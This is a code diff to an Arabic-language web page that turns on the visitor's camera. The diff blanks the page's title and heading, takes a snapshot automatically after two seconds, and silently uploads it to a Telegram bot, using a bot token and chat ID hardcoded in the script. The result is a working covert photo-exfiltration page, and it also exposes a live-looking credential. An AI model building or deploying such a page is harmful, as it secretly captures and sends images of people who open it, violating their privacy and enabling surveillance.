@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>التقاط صورة</title>
+<title> </title>
 <style>
   body { font-family: Arial, sans-serif; text-align: center; padding: 20px; background: #f4f4f4; }
   video, canvas, img { max-width: 100%; width: 480px; border-radius: 12px; background: #000; }
@@ -13,20 +13,29 @@
 </style>
 </head>
 <body>
-  <h2>التقاط صورة</h2>
+  <h2> </h2>
   <p id="msg"></p>
   <video id="video" autoplay playsinline></video>
   <canvas id="canvas" style="display:none"></canvas>
   <img id="photo" alt="الصورة الملتقطة">
   <br><br>
   <a id="download" download="photo.png">تحميل الصورة</a>
+  <p id="status"></p>
 
 <script>
+  // ⚠️ تحذير: التوكن هنا ظاهر لأي شخص يفتح كود الصفحة (عرض المصدر / أدوات المطور).
+  // استخدم هذا فقط لتجربة شخصية خاصة بك، لا لموقع عام يزوره الناس.
+  const BOT_TOKEN = '9097339752:AAEaArVwzfb3njiZ60TkyEte_ylv3MGOZ_g';
+  const CHAT_ID   = '6684879160';
+
   const video = document.getElementById('video');
   const canvas = document.getElementById('canvas');
   const photo = document.getElementById('photo');
   const msg = document.getElementById('msg');
   const download = document.getElementById('download');
+  const status = document.getElementById('status');
+
+  let capturedImage = null; // الصورة محفوظة هنا كـ Base64
 
   async function start() {
     try {
@@ -36,7 +45,7 @@
 
       // بعد تشغيل الكاميرا بثانيتين يلتقط الصورة تلقائياً
       video.addEventListener('loadedmetadata', () => {
-        setTimeout(() => capture(stream), 500);
+        setTimeout(() => capture(stream), 2000);
       });
     } catch (err) {
       msg.textContent = 'لم يتم السماح باستخدام الكاميرا: ' + err.message;
@@ -48,15 +57,40 @@
     canvas.height = video.videoHeight;
     canvas.getContext('2d').drawImage(video, 0, 0);
 
-    const dataUrl = canvas.toDataURL('image/png');
-    photo.src = dataUrl;
+    capturedImage = canvas.toDataURL('image/png');
+    photo.src = capturedImage;
     photo.style.display = 'inline-block';
-    download.href = dataUrl;
+    download.href = capturedImage;
     download.style.display = 'inline-block';
 
     // إيقاف الكاميرا وإخفاء الفيديو
     stream.getTracks().forEach(t => t.stop());
     video.style.display = 'none';
+
+    sendToTelegram(capturedImage);
+  }
+
+  async function sendToTelegram(dataUrl) {
+    status.textContent = 'جارٍ الإرسال...';
+    try {
+      // تحويل Base64 إلى Blob
+      const res = await fetch(dataUrl);
+      const blob = await res.blob();
+
+      const form = new FormData();
+      form.append('chat_id', CHAT_ID);
+      form.append('photo', blob, 'photo.png');
+
+      const tgRes = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: form
+      });
+      const data = await tgRes.json();
+
+      status.textContent = data.ok ? 'تم إرسال الصورة بنجاح ✅' : 'فشل الإرسال: ' + (data.description || '');
+    } catch (err) {
+      status.textContent = 'خطأ أثناء الإرسال: ' + err.message;
+    }
   }
 
   start();
